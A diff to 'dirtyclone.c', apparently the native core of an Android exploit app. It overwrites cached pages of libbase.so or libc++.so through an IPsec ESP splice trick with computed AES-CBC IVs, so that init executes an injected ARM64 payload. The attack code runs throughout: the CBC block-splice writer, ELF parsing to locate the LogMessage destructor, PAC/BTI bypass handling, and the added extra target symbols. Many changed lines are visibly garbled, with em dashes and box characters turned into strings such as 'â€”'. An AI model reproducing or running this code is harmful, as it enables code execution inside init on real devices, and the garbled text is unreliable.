@@ -1,11 +1,11 @@
 /*
- * dirtyclone.c — init-side code execution via a page-cache write
+ * dirtyclone.c â€” init-side code execution via a page-cache write
  *
  * Orchestrates the full DFI exploit:
  *   A) ELF-parse libbase.so to find ~LogMessage destructor dynamically
  *   B) Patch payload template with live prologue + branch encodings
  *   C) Compute per-block CBC IVs (deterministic, zero brute force)
- *   D) Three-phase 16-byte block write (RETAA block → body → entry block)
+ *   D) Three-phase 16-byte block write (RETAA block â†’ body â†’ entry block)
  *   E) Verify via mmap
  *
  * CBC block mode: AES-CBC decryption writes 16 bytes (4 ARM64 instructions)
@@ -13,7 +13,7 @@
  *   IV = AES_DEC(key, old_content) XOR desired_content
  * Total operations: ~36 CBC block writes. Zero intermediate states.
  *
- * ALL offsets discovered dynamically at runtime — NO hardcoded addresses.
+ * ALL offsets discovered dynamically at runtime â€” NO hardcoded addresses.
  */
 #define _GNU_SOURCE
 #include <jni.h>
@@ -57,14 +57,14 @@ static int cpu_has_pac(void) {
     return 0;
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
  * Log buffer + real-time JNI callback
- * ═══════════════════════════════════════════════════════════════════════ */
-#define LOG_BUF_SIZE 262144  /* 256KB ring buffer — large enough to hold all exploit phase output without truncating success markers that Java parses */
-static char g_log[LOG_BUF_SIZE];  /* Accumulates all exploit output — returned to Java as a single String at the end */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
+#define LOG_BUF_SIZE 262144  /* 256KB ring buffer â€” large enough to hold all exploit phase output without truncating success markers that Java parses */
+static char g_log[LOG_BUF_SIZE];  /* Accumulates all exploit output â€” returned to Java as a single String at the end */
 static int g_log_pos = 0;        /* Current write position in g_log */
 
-static JNIEnv *g_env = NULL;          /* JNI environment pointer — valid only during nativeDfiExploit() call */
+static JNIEnv *g_env = NULL;          /* JNI environment pointer â€” valid only during nativeDfiExploit() call */
 static jobject g_callback = NULL;     /* Java callback object implementing onNativeProgress(String) for real-time UI updates */
 static jmethodID g_appendLog_mid = NULL;  /* Cached method ID for the callback's onNativeProgress method */
 
@@ -73,9 +73,9 @@ static void log_clear(void) {
     g_log[0] = '\0';
 }
 
-static const uint8_t *g_payload_bytes = NULL;     /* Points to current payload binary — used to emit hex dumps during progress reporting */
-static int g_payload_byte_count = 0;              /* Payload size in bytes — used to calculate block counts and hex dump ranges */
-static int g_last_reported_written = 0;           /* Last reported block count — prevents duplicate hex dump emission */
+static const uint8_t *g_payload_bytes = NULL;     /* Points to current payload binary â€” used to emit hex dumps during progress reporting */
+static int g_payload_byte_count = 0;              /* Payload size in bytes â€” used to calculate block counts and hex dump ranges */
+static int g_last_reported_written = 0;           /* Last reported block count â€” prevents duplicate hex dump emission */
 
 /* Keep the corrupted page resident until the init-side hook has fired.  A
  * clean file page can otherwise be reclaimed within seconds under Android's
@@ -192,7 +192,7 @@ static const char *sanitize_output(const char *raw, char *buf, size_t bufsz) {
     (void)buf;
     (void)bufsz;
 
-    /* ── Success markers: add [WH] tag for white highlight in UI ── */
+    /* â”€â”€ Success markers: add [WH] tag for white highlight in UI â”€â”€ */
     if (strstr(raw, "PAGE CACHE MODIFIED") || strstr(raw, "PAYLOAD DEPLOYED")) {
         snprintf(buf, bufsz, "[WH]\n%s", raw);
         return buf;
@@ -232,13 +232,13 @@ static void log_append(const char *fmt, ...) {
     }
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
  * AES-256 Key Expansion (NEON)
- * ═══════════════════════════════════════════════════════════════════════ */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
-static uint8x16_t aes256_rk[15];  /* AES-256 encryption round keys — 15 keys (initial + 14 rounds) expanded from 256-bit key via FIPS 197 key schedule */
+static uint8x16_t aes256_rk[15];  /* AES-256 encryption round keys â€” 15 keys (initial + 14 rounds) expanded from 256-bit key via FIPS 197 key schedule */
 
-/* AES SubBytes substitution box (FIPS 197, Section 5.1.1) — multiplicative inverse in GF(2^8) + affine transform */
+/* AES SubBytes substitution box (FIPS 197, Section 5.1.1) â€” multiplicative inverse in GF(2^8) + affine transform */
 static const uint8_t sbox[256] = {
     0x63,0x7c,0x77,0x7b,0xf2,0x6b,0x6f,0xc5,0x30,0x01,0x67,0x2b,0xfe,0xd7,0xab,0x76,
     0xca,0x82,0xc9,0x7d,0xfa,0x59,0x47,0xf0,0xad,0xd4,0xa2,0xaf,0x9c,0xa4,0x72,0xc0,
@@ -270,7 +270,7 @@ static inline uint32_t rot_word(uint32_t w) {
 }
 
 static void aes256_key_expand(const uint8_t key[32]) {
-    static const uint8_t rcon[] = {1,2,4,8,16,32,64};  /* AES round constants (FIPS 197, Section 5.2) — powers of x in GF(2^8), 7 values for AES-256's 14 rounds */
+    static const uint8_t rcon[] = {1,2,4,8,16,32,64};  /* AES round constants (FIPS 197, Section 5.2) â€” powers of x in GF(2^8), 7 values for AES-256's 14 rounds */
     uint32_t w[60];
     memcpy(w, key, 32);
 
@@ -312,15 +312,15 @@ static void aes256_ecb_block(const uint8_t in[16], uint8_t out[16]) {
     vst1q_u8(out, blk);
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
- * AES-256 ECB DECRYPT (NEON) — inverse cipher for CBC IV computation
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+ * AES-256 ECB DECRYPT (NEON) â€” inverse cipher for CBC IV computation
  *
  * Decrypt round keys are encryption keys in REVERSE order with
  * InvMixColumns (vaesimcq_u8) applied to keys 1-13.
- * Keys 0 and 14 are used as-is but swapped (enc[14]→dk[0], enc[0]→dk[14]).
- * ═══════════════════════════════════════════════════════════════════════ */
+ * Keys 0 and 14 are used as-is but swapped (enc[14]â†’dk[0], enc[0]â†’dk[14]).
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
-static uint8x16_t aes256_dk[15];  /* AES-256 decryption round keys — encryption keys reversed with InvMixColumns applied to keys 1-13 */
+static uint8x16_t aes256_dk[15];  /* AES-256 decryption round keys â€” encryption keys reversed with InvMixColumns applied to keys 1-13 */
 
 static void aes256_prepare_decrypt_keys(void) {
     aes256_dk[0] = aes256_rk[14];
@@ -353,18 +353,18 @@ static void aes256_ecb_decrypt_block(const uint8_t in[16], uint8_t out[16]) {
     vst1q_u8(out, blk);
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
- * SHA-256 (FIPS 180-4) — plain C, used only for HMAC (~44 calls/run)
- * ═══════════════════════════════════════════════════════════════════════ */
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+ * SHA-256 (FIPS 180-4) â€” plain C, used only for HMAC (~44 calls/run)
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
-/* SHA-256 hash context (FIPS 180-4) — accumulates message data and intermediate hash state */
+/* SHA-256 hash context (FIPS 180-4) â€” accumulates message data and intermediate hash state */
 typedef struct {
-    uint32_t state[8];  /* H(i) — eight 32-bit working variables (a through h), initialized to H(0) constants */
-    uint64_t count;     /* Total bytes processed so far — used for final padding length field */
-    uint8_t buf[64];    /* Partial block buffer — SHA-256 processes 512-bit (64-byte) blocks */
+    uint32_t state[8];  /* H(i) â€” eight 32-bit working variables (a through h), initialized to H(0) constants */
+    uint64_t count;     /* Total bytes processed so far â€” used for final padding length field */
+    uint8_t buf[64];    /* Partial block buffer â€” SHA-256 processes 512-bit (64-byte) blocks */
 } sha256_ctx;
 
-/* SHA-256 round constants (FIPS 180-4, Section 4.2.2) — first 32 bits of fractional parts of cube roots of first 64 primes */
+/* SHA-256 round constants (FIPS 180-4, Section 4.2.2) â€” first 32 bits of fractional parts of cube roots of first 64 primes */
 static const uint32_t sha256_k[64] = {
     0x428a2f98,0x71374491,0xb5c0fbcf,0xe9b5dba5,0x3956c25b,0x59f111f1,0x923f82a4,0xab1c5ed5,
     0xd807aa98,0x12835b01,0x243185be,0x550c7dc3,0x72be5d74,0x80deb1fe,0x9bdc06a7,0xc19bf174,
@@ -404,7 +404,7 @@ static void sha256_transform(sha256_ctx *ctx, const uint8_t data[64]) {
 }
 
 static void sha256_init(sha256_ctx *ctx) {
-    /* SHA-256 initial hash values H(0) (FIPS 180-4, Section 5.3.3) — first 32 bits of fractional parts of square roots of first 8 primes */
+    /* SHA-256 initial hash values H(0) (FIPS 180-4, Section 5.3.3) â€” first 32 bits of fractional parts of square roots of first 8 primes */
     ctx->state[0]=0x6a09e667; ctx->state[1]=0xbb67ae85;
     ctx->state[2]=0x3c6ef372; ctx->state[3]=0xa54ff53a;
     ctx->state[4]=0x510e527f; ctx->state[5]=0x9b05688c;
@@ -446,9 +446,9 @@ static void sha256_final(sha256_ctx *ctx, uint8_t out[32]) {
     }
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
  * HMAC-SHA256 (RFC 2104)
- * ═══════════════════════════════════════════════════════════════════════ */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
 static void hmac_sha256(const uint8_t *key, int key_len,
                         const uint8_t *msg, int msg_len,
@@ -462,8 +462,8 @@ static void hmac_sha256(const uint8_t *key, int key_len,
         key = tk;
         key_len = 32;
     }
-    memset(k_ipad, 0x36, 64);  /* HMAC inner padding constant (RFC 2104, Section 2) — XOR'd with key to create inner hash input */
-    memset(k_opad, 0x5c, 64);  /* HMAC outer padding constant (RFC 2104, Section 2) — XOR'd with key to create outer hash input */
+    memset(k_ipad, 0x36, 64);  /* HMAC inner padding constant (RFC 2104, Section 2) â€” XOR'd with key to create inner hash input */
+    memset(k_opad, 0x5c, 64);  /* HMAC outer padding constant (RFC 2104, Section 2) â€” XOR'd with key to create outer hash input */
     for (int i = 0; i < key_len; i++) {
         k_ipad[i] ^= key[i];
         k_opad[i] ^= key[i];
@@ -480,13 +480,13 @@ static void hmac_sha256(const uint8_t *key, int key_len,
     sha256_final(&ctx, out);
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
- * CBC IV computation — deterministic, zero brute force
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+ * CBC IV computation â€” deterministic, zero brute force
  *
  * For CBC decryption: plaintext = AES_DEC(key, ciphertext) XOR IV
  * The splice'd page cache content IS the ciphertext. We control IV.
  *   IV = AES_DEC(key, old_content) XOR desired_content
- * ═══════════════════════════════════════════════════════════════════════ */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
 static void compute_cbc_iv(const uint8_t old_content[16],
                            const uint8_t desired[16],
@@ -497,7 +497,7 @@ static void compute_cbc_iv(const uint8_t old_content[16],
         iv_out[i] = dec[i] ^ desired[i];
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
  * CBC 16-byte Block Splice Write
  *
  * ESP packet layout:
@@ -507,7 +507,7 @@ static void compute_cbc_iv(const uint8_t old_content[16],
  *
  * authenc(hmac(sha256),cbc(aes)) verifies HMAC FIRST, then decrypts.
  * HMAC covers: ESP_hdr || IV || ciphertext.
- * ═══════════════════════════════════════════════════════════════════════ */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
 #define ESP_HDR_LEN    8    /* IPsec ESP header: SPI(4 bytes) + Sequence Number(4 bytes) per RFC 4303 Section 2 */
 #define CBC_IV_LEN    16   /* AES-CBC initialization vector length = AES block size (128 bits) per FIPS 197 */
@@ -518,10 +518,10 @@ static int do_cbc_block_splice(int target_fd, int file_offset,      /* fd to the
                                const uint8_t old_content[16],       /* current 16-byte content at file_offset (used for CBC IV computation) */
                                const uint8_t desired[16],           /* desired 16-byte content to write via page cache corruption */
                                const uint8_t *hmac_key, int hmac_key_len,  /* HMAC-SHA256 key for ESP authentication (from IPsec SA) */
-                               int icv_len,                         /* ICV (Integrity Check Value) truncation length — how many bytes of HMAC to include in ESP trailer */
+                               int icv_len,                         /* ICV (Integrity Check Value) truncation length â€” how many bytes of HMAC to include in ESP trailer */
                                uint32_t spi, uint32_t seq_num, int udp_sock)  /* ESP Security Parameters Index, monotonic sequence number, connected UDP socket fd */
 {
-    /* Always write every block unconditionally — no skip optimization.
+    /* Always write every block unconditionally â€” no skip optimization.
      *
      * On re-frag (second DirtyFrag trigger), the page cache contains PAYLOAD
      * bytes from the first frag. The `original` array is read from the page
@@ -531,7 +531,7 @@ static int do_cbc_block_splice(int target_fd, int file_offset,      /* fd to the
      * unchanged). Skipping these blocks would leave Phase 1 (RETAA+NOPs)
      * and Phase 3 (entry block) as the ONLY writes, creating a dangerous
      * partial state between them where ~LogMessage has RETAA at entry but
-     * payload body following — which crashes init.
+     * payload body following â€” which crashes init.
      *
      * Writing all blocks blind is safe and eliminates the partial-state
      * window entirely. */
@@ -628,12 +628,12 @@ static int do_cbc_block_splice(int target_fd, int file_offset,      /* fd to the
 
     close(pipefd[0]);
     close(pipefd[1]);
-    return 1;  /* success: block write dispatched (always 1, never 0 — skip optimization removed) */
+    return 1;  /* success: block write dispatched (always 1, never 0 â€” skip optimization removed) */
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
  * Verification via mmap
- * ═══════════════════════════════════════════════════════════════════════ */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
 static int verify_write(const char *filepath, int file_offset,
                         const uint8_t *expected, int expected_len) {
@@ -689,9 +689,9 @@ static int verify_write(const char *filepath, int file_offset,
     return result;
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
  * UDP Socket Creation
- * ═══════════════════════════════════════════════════════════════════════ */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
 static int create_udp_socket(int encap_port, int sender_port) {
     int sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
@@ -729,15 +729,15 @@ static int create_udp_socket(int encap_port, int sender_port) {
     return sock;
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
- * Payload layout discovery — ALL structural offsets are found at runtime
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+ * Payload layout discovery â€” ALL structural offsets are found at runtime
  * by scanning the payload binary. Zero hardcoded offsets.
- * ═══════════════════════════════════════════════════════════════════════ */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
-#define ARM64_NOP 0xD503201F  /* ARM64 NOP encoding: HINT #0 (ARMv8-A, C6.2.163) — used as placeholder slots in payload template */
+#define ARM64_NOP 0xD503201F  /* ARM64 NOP encoding: HINT #0 (ARMv8-A, C6.2.163) â€” used as placeholder slots in payload template */
 
-/* Payload template layout — discovered at runtime by scanning for the longest NOP run in the payload binary */
-/* Target symbol names — C++ mangled names for android::base::LogMessage::~LogMessage() */
+/* Payload template layout â€” discovered at runtime by scanning for the longest NOP run in the payload binary */
+/* Target symbol names â€” C++ mangled names for android::base::LogMessage::~LogMessage() */
 /* libbase logging entry points init calls.  D2/D1 are the LogMessage
  * destructor (the preferred, smallest target); LogLine is a larger fallback for
  * builds where the destructor is too small to host the relay. */
@@ -745,14 +745,16 @@ static const char *TARGET_SYMBOLS[] = {
     "_ZN7android4base10LogMessageD2Ev",
     "_ZN7android4base10LogMessageD1Ev",
     "_ZN7android4base10LogMessage7LogLineEPKcjNS0_11LogSeverityES3_S3_",
+    "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
     NULL
 };
-
-/* Target library paths — APEX location (Android 12+) is checked first since that is where init loads libbase from; /system fallback for pre-APEX devices */
+/* Target library paths â€” APEX location (Android 12+) is checked first since that is where init loads libbase from; /system fallback for pre-APEX devices */
 static const char *LIBBASE_CANDIDATES[] = {
-    "/apex/com.android.base/lib64/libbase.so",  /* APEX module path — primary on Android 12+ (init links against this copy) */
-    "/system/lib64/libbase.so",                  /* Legacy system path — fallback for older devices without APEX */
-    NULL                                         /* Sentinel — terminates candidate list */
+    "/apex/com.android.base/lib64/libbase.so",
+    "/system/lib64/libbase.so",
+    "/apex/com.android.runtime/lib64/libc++.so",
+    "/system/lib64/libc++.so",
+    NULL
 };
 
 static const char *resolve_libbase_path(void) {
@@ -766,23 +768,23 @@ static const char *resolve_libbase_path(void) {
     return "/system/lib64/libbase.so";
 }
 
-/* ARM64 RET instruction: return to address in X30/LR (ARMv8-A, C6.2.209) — scanned backward from function end to find epilogue */
+/* ARM64 RET instruction: return to address in X30/LR (ARMv8-A, C6.2.209) â€” scanned backward from function end to find epilogue */
 #define ARM64_RET 0xd65f03c0
 
-/* ═══════════════════════════════════════════════════════════════════════
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
  * ELF-64 Parser: find ~LogMessage destructor dynamically
- * ═══════════════════════════════════════════════════════════════════════ */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
-/* ELF parse results — all fields discovered dynamically from the .dynsym table and function body scan */
+/* ELF parse results â€” all fields discovered dynamically from the .dynsym table and function body scan */
 typedef struct {
-    uint64_t func_offset;    /* st_value from ELF .dynsym — file offset where ~LogMessage starts */
-    uint64_t func_size;      /* st_size from ELF .dynsym — total function body in bytes */
-    uint8_t  prologue[28];   /* prologue instructions (up to 7) — read from function body after BTI/PAC skip, count matched to epilogue */
-    int      prologue_count; /* number of prologue instructions — discovered by counting epilogue instructions backward from RET */
-    int      ret_offset;     /* byte offset of RET/RETAA/RETAB from function start — found by backward scan from function end */
+    uint64_t func_offset;    /* st_value from ELF .dynsym â€” file offset where ~LogMessage starts */
+    uint64_t func_size;      /* st_size from ELF .dynsym â€” total function body in bytes */
+    uint8_t  prologue[28];   /* prologue instructions (up to 7) â€” read from function body after BTI/PAC skip, count matched to epilogue */
+    int      prologue_count; /* number of prologue instructions â€” discovered by counting epilogue instructions backward from RET */
+    int      ret_offset;     /* byte offset of RET/RETAA/RETAB from function start â€” found by backward scan from function end */
     int      found;          /* 1 if ~LogMessage symbol was found in .dynsym, 0 otherwise */
     int      bti_skip;       /* 4 if function starts with BTI/PAC landing pad (must be preserved), else 0 */
-    uint32_t word0;          /* first instruction of function — determines Phase 1 strategy (PACIASP/PACIBSP/BTI/none) */
+    uint32_t word0;          /* first instruction of function â€” determines Phase 1 strategy (PACIASP/PACIBSP/BTI/none) */
 } elf_result_t;
 
 static int parse_elf_find_logmessage(const char *path, elf_result_t *result,
@@ -909,15 +911,15 @@ static int parse_elf_find_logmessage(const char *path, elf_result_t *result,
      * BTI c/j/jc AND PACIASP/PACIBSP are all valid landing pads for BLR.
      * We must preserve word 0 and shift the payload to word 1. */
     memcpy(&result->word0, base + result->func_offset, 4);
-    if (result->word0 == 0xD503245F ||  /* BTI c  (HINT #34, ARMv8.5-A) — landing pad for indirect CALL (BLR) */
-        result->word0 == 0xD503249F ||  /* BTI j  (HINT #36, ARMv8.5-A) — landing pad for indirect JUMP (BR) */
-        result->word0 == 0xD50324DF ||  /* BTI jc (HINT #38, ARMv8.5-A) — landing pad for both BR and BLR */
-        result->word0 == 0xD503233F ||  /* PACIASP (HINT #25, ARMv8.3-A) — sign X30 with SP using key A, also valid BTI landing pad */
-        result->word0 == 0xD503237F) {  /* PACIBSP (HINT #27, ARMv8.3-A) — sign X30 with SP using key B */
+    if (result->word0 == 0xD503245F ||  /* BTI c  (HINT #34, ARMv8.5-A) â€” landing pad for indirect CALL (BLR) */
+        result->word0 == 0xD503249F ||  /* BTI j  (HINT #36, ARMv8.5-A) â€” landing pad for indirect JUMP (BR) */
+        result->word0 == 0xD50324DF ||  /* BTI jc (HINT #38, ARMv8.5-A) â€” landing pad for both BR and BLR */
+        result->word0 == 0xD503233F ||  /* PACIASP (HINT #25, ARMv8.3-A) â€” sign X30 with SP using key A, also valid BTI landing pad */
+        result->word0 == 0xD503237F) {  /* PACIBSP (HINT #27, ARMv8.3-A) â€” sign X30 with SP using key B */
         result->bti_skip = 4;
         const char *name = (result->word0 == 0xD503233F) ? "PACIASP" :
                            (result->word0 == 0xD503237F) ? "PACIBSP" : "BTI";
-        log_append("ELF: %s (0x%08x) at entry — preserving word 0\n", name, result->word0);
+        log_append("ELF: %s (0x%08x) at entry â€” preserving word 0\n", name, result->word0);
     } else {
         result->bti_skip = 0;
         log_append("ELF: No BTI/PAC landing pad at entry (word0=0x%08x)\n", result->word0);
@@ -940,7 +942,7 @@ static int parse_elf_find_logmessage(const char *path, elf_result_t *result,
                 log_append("FATAL: ~LogMessage already carries the DirtyClone payload (+%d)\n", off);
                 log_append("Re-fragging would corrupt the page cache and can kill init.\n");
                 log_append("Reboot to clear the page cache, then try again.\n");
-                flush_to_ui("[ERR] Page cache already fragged — reboot first!\n");
+                flush_to_ui("[ERR] Page cache already fragged â€” reboot first!\n");
                 munmap(map, file_size);
                 close(fd);
                 return -1;
@@ -968,7 +970,7 @@ static int parse_elf_find_logmessage(const char *path, elf_result_t *result,
         for (int w = func_words - 1; w >= 0; w--) {
             uint32_t insn;
             memcpy(&insn, func_start + w * 4, 4);
-            /* RETAA = 0xd65f0bff (ARMv8.3-A) — authenticate X30 with key A then return; RETAB = 0xd65f0fff — same with key B */
+            /* RETAA = 0xd65f0bff (ARMv8.3-A) â€” authenticate X30 with key A then return; RETAB = 0xd65f0fff â€” same with key B */
             if (insn == 0xd65f0bff || insn == 0xd65f0fff) {
                 result->ret_offset = w * 4;
                 log_append("ELF: found RETAA/RETAB at +%d\n", result->ret_offset);
@@ -995,7 +997,7 @@ static int parse_elf_find_logmessage(const char *path, elf_result_t *result,
         memcpy(&insn, func_start + w * 4, 4);
         int is_epi = 0;
         /* LDP 64-bit: bits[31:22] identify the addressing mode. 0x2A5=signed-offset, 0x2A7=pre-indexed, 0x2A3=post-indexed */
-        uint32_t opc = (insn >> 22) & 0x3FF;  /* Extract bits[31:22] — LDP/STP addressing mode field */
+        uint32_t opc = (insn >> 22) & 0x3FF;  /* Extract bits[31:22] â€” LDP/STP addressing mode field */
         if (opc == 0x2A5 || opc == 0x2A7 || opc == 0x2A3)  /* LDP X-reg: signed-offset (A94xxxxx), pre-indexed (A9Cxxxxx), post-indexed (A8Cxxxxx) */
             is_epi = 1;
         /* LDR 64-bit: unsigned offset (F94xxxxx), pre-indexed (F84xx0Cxx), post-indexed (F84xx04xx) */
@@ -1003,13 +1005,13 @@ static int parse_elf_find_logmessage(const char *path, elf_result_t *result,
             (insn & 0xFFE00C00) == 0xF8400C00 ||   /* pre-indexed: mask isolates size+opc+addressing-mode bits, 0xC00 = pre-index encoding */
             (insn & 0xFFE00C00) == 0xF8400400)      /* post-indexed: 0x400 = post-index encoding */
             is_epi = 1;
-        /* ADD SP, SP, #imm — mask 0xFF0003FF: bits[31:24]=opcode+sf, bits[9:0]=Rd+Rn=SP(31). Matches stack deallocation */
+        /* ADD SP, SP, #imm â€” mask 0xFF0003FF: bits[31:24]=opcode+sf, bits[9:0]=Rd+Rn=SP(31). Matches stack deallocation */
         if ((insn & 0xFF0003FF) == 0x910003FF)
             is_epi = 1;
-        /* ADD SP, X29, #imm — mask 0xFFC003FF: bits[31:22]=opcode, bits[9:0]=Rd=SP+Rn=X29. Restores SP from frame pointer */
+        /* ADD SP, X29, #imm â€” mask 0xFFC003FF: bits[31:22]=opcode, bits[9:0]=Rd=SP+Rn=X29. Restores SP from frame pointer */
         if ((insn & 0xFFC003FF) == 0x910003BF)
             is_epi = 1;
-        /* AUTIASP (0xD50323BF, HINT #29) — authenticate X30 with key A; AUTIBSP (0xD50323FF, HINT #31) — key B */
+        /* AUTIASP (0xD50323BF, HINT #29) â€” authenticate X30 with key A; AUTIBSP (0xD50323FF, HINT #31) â€” key B */
         if (insn == 0xD50323BF || insn == 0xD50323FF)
             is_epi = 1;
         if (!is_epi) break;
@@ -1060,7 +1062,7 @@ static int parse_elf_find_logmessage(const char *path, elf_result_t *result,
     int epi_start = result->ret_offset - epi_count * 4;
     int payload_end = payload_size + result->bti_skip;
     if (epi_start > payload_end) {
-        log_append("ELF: Epilogue at function+%d (past payload end at +%d — SAFE)\n",
+        log_append("ELF: Epilogue at function+%d (past payload end at +%d â€” SAFE)\n",
                    epi_start, payload_end);
         for (int j = 0; j < epi_count; j++) {
             uint32_t einsn;
@@ -1068,7 +1070,7 @@ static int parse_elf_find_logmessage(const char *path, elf_result_t *result,
             log_append("  epilogue[%d]: 0x%08x\n", j, einsn);
         }
     } else {
-        log_append("ELF: Epilogue at +%d overlaps payload zone (+%d) — OK, payload has own restore\n",
+        log_append("ELF: Epilogue at +%d overlaps payload zone (+%d) â€” OK, payload has own restore\n",
                    epi_start, payload_end);
     }
 
@@ -1077,11 +1079,11 @@ static int parse_elf_find_logmessage(const char *path, elf_result_t *result,
     return 0;
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
